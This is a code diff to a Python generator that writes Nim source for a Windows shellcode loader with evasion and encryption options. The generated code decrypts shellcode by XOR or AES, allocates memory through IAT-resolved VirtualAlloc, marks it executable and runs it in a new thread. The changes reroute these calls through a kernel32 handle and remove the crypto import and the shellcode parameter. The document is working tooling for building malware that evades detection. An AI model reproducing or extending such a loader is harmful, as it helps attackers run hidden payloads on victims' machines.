@@ -8,14 +8,13 @@ def add_import():
     return"""
 import winim/lean
 import winim/core
-import nimcrypto/[aes, gcm]
+
     """
 
-def generate_main_function(evasion_options,encryption_options,shellcode_declaration):
+def generate_main_function(evasion_options,encryption_options):
 
     main=["proc Main() ="]
     
-    main.extend(shellcode_declaration)
     if encryption_options["xor"]:
         main.extend(["  let shellcode_decrypted = xor_tab(shellcode)"]),
     elif encryption_options["aes"]:
@@ -36,22 +35,17 @@ def generate_main_function(evasion_options,encryption_options,shellcode_declarat
         ])
     if evasion_options["iat"]:
         main.extend([
-            f"  let allocated = iat_VirtualAlloc(nil, shellcode.len, MEM_COMMIT, PAGE_READWRITE)",
+            f"  let kernel32 = LoadLibraryA(\"kernel32.dll\")",
+            "",
+            f"  let allocated = iat_VirtualAlloc(kernel32, shellcode.len)",
             "",
             f"  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)",
             "",
             "  var oldProtect: DWORD",
-            f"  discard iat_VirtualProtect(allocated, cast[SIZE_T](shellcode.len), PAGE_EXECUTE_READ, addr oldProtect)",
+            f"  discard iat_VirtualProtect(kernel32,allocated, cast[SIZE_T](shellcode.len), PAGE_EXECUTE_READ, addr oldProtect)",
             "",
             "  var threadId: DWORD",
-            "  let thread = iat_CreateThread(",
-            "    nil,",
-            "    0,",
-            "    cast[LPTHREAD_START_ROUTINE](allocated),",
-            "    nil,",
-            "    0,",
-            "    addr threadId",
-            "  )",
+            "  let thread = iat_CreateThread(kernel32,addr threadId,cast[LPTHREAD_START_ROUTINE](allocated))",
             "",
             "  if thread == 0:",
             "    echo \"Thread creation failed\"",
